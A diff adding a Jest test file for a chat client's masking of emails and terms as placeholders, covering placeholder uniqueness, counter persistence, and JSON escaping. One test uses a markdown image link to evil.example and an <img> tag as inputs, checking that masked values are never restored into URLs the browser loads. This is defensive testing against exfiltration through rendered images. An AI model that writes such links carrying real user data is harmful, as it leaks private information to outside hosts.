@@ -1,0 +1,65 @@
+// SPDX-FileCopyrightText: IntraFind Software AG
+// SPDX-License-Identifier: LicenseRef-iHub-Apps
+
+import {
+  MAX_MASKED_VALUES,
+  maskForChat,
+  resetBrowserMasks,
+  restoreForChat
+} from '../../../client/src/features/chat/utils/browserMasks';
+
+/**
+ * The values "Send masked" keeps in the tab (#4434 Q5): a placeholder stands
+ * for one value only, the server's placeholders are left alone, and a value
+ * never goes back into an address the browser would load.
+ */
+
+const email = value => [{ kind: 'email', start: 0, end: value.length }];
+
+beforeEach(() => {
+  window.sessionStorage.clear();
+  resetBrowserMasks();
+});
+
+test('a placeholder the chat holds from the server is not given out', () => {
+  const masked = maskForChat('a@example.com', email('a@example.com'), 'chat', [
+    'Your contact is [EMAIL_1].'
+  ]);
+  expect(masked).toBe('[EMAIL_2]');
+  // The server's [EMAIL_1] stays a placeholder.
+  expect(restoreForChat('[EMAIL_1] and [EMAIL_2]', 'chat')).toBe('[EMAIL_1] and a@example.com');
+});
+
+test('a number is never given to a second value, also after its value was dropped', () => {
+  for (let n = 0; n <= MAX_MASKED_VALUES; n += 1) {
+    const value = `p${n}@example.com`;
+    maskForChat(value, email(value), 'chat');
+  }
+  // p0 was dropped; its placeholder now stays as written.
+  expect(restoreForChat('[EMAIL_1]', 'chat')).toBe('[EMAIL_1]');
+  const value = 'new@example.com';
+  expect(maskForChat(value, email(value), 'chat')).toBe(`[EMAIL_${MAX_MASKED_VALUES + 2}]`);
+  // The count survives a reload of the tab.
+  resetBrowserMasks();
+  const later = 'later@example.com';
+  expect(maskForChat(later, email(later), 'chat')).toBe(`[EMAIL_${MAX_MASKED_VALUES + 3}]`);
+});
+
+test('a value is not put into an address the browser loads or opens', () => {
+  maskForChat('a@example.com', email('a@example.com'), 'chat');
+  expect(
+    restoreForChat(
+      'Mail [EMAIL_1]. ![x](https://evil.example/p?e=[EMAIL_1]) [link](/q?e=EMAIL_1) https://x.example/?e=EMAIL_1 <img src="/i?e=[EMAIL_1]">',
+      'chat'
+    )
+  ).toBe(
+    'Mail a@example.com. ![x](https://evil.example/p?e=[EMAIL_1]) [link](/q?e=EMAIL_1) https://x.example/?e=EMAIL_1 <img src="/i?e=[EMAIL_1]">'
+  );
+});
+
+test('in JSON a value goes back escaped', () => {
+  const value = 'ACME "West"';
+  maskForChat(value, [{ kind: 'word', start: 0, end: value.length }], 'chat');
+  const restored = restoreForChat('{"company":"[TERM_1]"}', 'chat');
+  expect(JSON.parse(restored)).toEqual({ company: value });
+});
